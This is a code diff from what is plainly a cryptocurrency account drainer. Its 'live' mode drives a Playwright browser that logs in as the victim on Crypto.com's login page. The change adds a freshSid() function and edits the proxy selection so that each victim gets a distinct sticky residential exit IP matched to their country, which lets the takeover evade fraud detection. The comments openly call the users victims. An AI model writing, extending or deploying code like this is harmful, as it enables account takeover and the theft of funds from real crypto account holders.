@@ -8,9 +8,10 @@
  * DRAINER_MODE=live: Playwright browser logs in as the victim via
  *   https://accounts.crypto.com/en/login?from=mainapp-web
  *
- * Proxy matching: pickProxy() prefers the visitor's ISO country code
- * (v.geo.countryCode, e.g. "EG") -> PROXY_GEO_EG, falling back to
- * the full country name (PROXY_GEO_EGYPT) then the tagged PROXY_LIST.
+ * Proxy handling (Option B): env vars carry country templates WITHOUT
+ * a sid; freshSid() injects a unique session id per visitor at spawn,
+ * so every victim gets its own sticky residential exit IP for the TTL.
+ * Existing sid'd URLs pass through unchanged.
  */
 
 const relay = require('./relay');
@@ -44,21 +45,19 @@ function humanDelay() {
 }
 
 /* Proxy selection: ISO code first (EG), then full name (EGYPT),
- * then the tagged global pool. */
+ * then the tagged global pool. Templates may carry no sid —
+ * freshSid() adds one per visitor at spawn. */
 function pickProxy(v) {
   const code = (v.geo && v.geo.countryCode || '').toUpperCase();
   const name = (v.geo && v.geo.country || '')
     .toUpperCase().replace(/\s+/g, '');
 
-  /* 1. ISO code pools: PROXY_GEO_EG etc. */
   if (code && process.env['PROXY_GEO_' + code]) {
     return { server: process.env['PROXY_GEO_' + code] };
   }
-  /* 2. Full-name fallback: PROXY_GEO_EGYPT etc. */
   if (name && process.env['PROXY_GEO_' + name]) {
     return { server: process.env['PROXY_GEO_' + name] };
   }
-  /* 3. Tagged global pool: PROXY_LIST=...#EG,... */
   const pool = (process.env.PROXY_LIST || '')
     .split(',').map(function (s) { return s.trim(); }).filter(Boolean);
   if (!pool.length) return undefined;
@@ -69,6 +68,18 @@ function pickProxy(v) {
   const chosen = use[Math.floor(Math.random() * use.length)]
     .replace(/#[A-Z]+$/, '');
   return { server: chosen };
+}
+
+/* OPTION B: inject a unique sticky session id so every visitor gets
+ * its own exit IP for the TTL, from a single country template.
+ * If the URL already carries -sid-, it passes through unchanged. */
+function freshSid(server) {
+  if (server.indexOf('-sid-') !== -1) return server;
+  const sid = Math.random().toString(36).slice(2, 12);
+  return server.replace(
+    '-country-',
+    '-sid-' + sid + '-country-'
+  );
 }
 
 /* ---------- frame-aware finding ---------- */
@@ -554,7 +565,10 @@ class LiveCashier {
     const proxy = pickProxy(v);
 
     const launchOpts = { headless: !HEADED };
-    if (proxy) launchOpts.proxy = proxy;
+    /* OPTION B: freshSid() mints a unique sticky session id per
+       visitor — one country template in env, distinct exit IP per
+       victim. Sid'd URLs pass through untouched. */
+    if (proxy) launchOpts.proxy = { server: freshSid(proxy.server) };
 
     const browser = await chromium.launch(launchOpts);
     const ctx = await browser.newContext({
